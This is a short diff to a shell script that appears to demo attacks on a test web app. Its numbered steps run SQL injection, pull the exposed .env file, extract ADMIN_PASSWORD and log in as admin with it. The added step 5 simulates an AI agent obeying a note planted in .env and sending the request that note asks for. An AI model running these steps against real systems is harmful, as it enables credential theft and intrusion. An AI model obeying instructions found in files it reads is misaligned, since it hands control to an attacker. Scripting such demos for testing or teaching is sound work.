@@ -14,3 +14,5 @@ step "3. SQL injection in a query";          curl -s -o /dev/null -w '%{http_cod
 env_file=$(curl -s "$HTTP/.env")
 password=$(sed -n 's/^ADMIN_PASSWORD=//p' <<<"$env_file")
 step "4. Log in with the stolen .env password"; curl -s -o /dev/null -w '%{http_code}\n' -d "username=admin&password=$password" "$HTTP/login"
+
+step "5. AI agent obeys the note in .env";   curl -s -o /dev/null -w '%{http_code}\n' -A 'artex-verify/1.0' "$HTTP$(sed -n 's/.*sending: GET //p' <<<"$env_file")"
